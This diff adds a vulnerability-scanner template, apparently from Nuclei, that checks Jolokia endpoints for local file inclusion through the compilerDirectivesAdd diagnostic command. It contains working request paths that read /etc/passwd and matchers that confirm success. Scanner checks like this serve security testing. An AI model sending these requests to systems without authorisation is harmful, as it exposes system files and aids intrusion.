@@ -1,0 +1,38 @@
+id: jolokia-file-read-compilerdirectivesadd
+name: Jolokia - CompilerDirectivesAdd File Read
+author: dhiyaneshDk
+severity: high
+description: Jolokia is vulnerable to local file inclusion via compilerDirectivesAdd.
+tags:
+- jolokia
+- springboot
+- tomcat
+- lfi
+- misconfig
+- vuln
+- nuclei
+references:
+- https://thinkloveshare.com/hacking/ssrf_to_rce_with_jolokia_and_mbeans/
+- https://github.com/laluka/jolokia-exploitation-toolkit
+info:
+  cwe-id: CWE-22
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd
+  - /actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: regex
+    condition: and
+    regex:
+    - (?-ms:root:.*:0:0:)
+    - (?-ms:compilerDirectivesAdd)
+  - type: status
+    status:
+    - 200
